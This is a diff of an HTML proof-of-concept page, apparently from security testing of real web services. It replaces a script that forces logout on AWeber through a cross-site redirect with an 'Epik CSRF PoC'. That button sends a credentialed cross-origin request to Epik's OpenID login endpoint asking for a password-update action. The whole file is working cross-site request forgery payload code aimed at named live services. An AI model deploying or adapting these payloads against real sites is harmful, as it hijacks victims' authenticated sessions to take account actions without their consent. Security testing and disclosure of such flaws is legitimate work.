@@ -2,18 +2,45 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta name="referrer" content="no-referrer">
-    <title>AWeber CSRF Security Test</title>
+    <title>Epik Authentication Flow Test</title>
 </head>
 <body>
-    <script>
-    "use strict";
-
-    (() => {
-        const target = "https://www.aweber.com/users/account/logout";
-        window.location.replace(target);
-    })();
-    </script>
+    <h2>Epik CSRF PoC</h2>
+    <button id="test">Run Authentication Test</button>
+    <pre id="result">Waiting...</pre>
+<script>
+    document.getElementById("test").onclick = async function () {
+        const endpoint =
+            "https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth";
+        const params = new URLSearchParams({
+            client_id: "account-console",
+            redirect_uri:
+                "https://id.epik.com/auth/realms/epik/account/account-security/signing-in",
+            response_mode: "query",
+            response_type: "code",
+            scope: "openid",
+            state: crypto.randomUUID(),
+            nonce: crypto.randomUUID(),
+            kc_action: "UPDATE_PASSWORD",
+            code_challenge: "TEST_CHALLENGE",
+            code_challenge_method: "S256"
+        });
+        const url = endpoint + "?" + params.toString();
+        document.getElementById("result").textContent =
+            "Sending request...";
+        try {
+            await fetch(url, {
+                method: "GET",
+                mode: "no-cors",
+                credentials: "include"
+            });
+            document.getElementById("result").textContent =
+                "Request dispatched. Check DevTools Network and Cookies.";
+        } catch (error) {
+            document.getElementById("result").textContent =
+                "Request failed: " + error.message;
+        }
+    };
+</script>
 </body>
 </html>
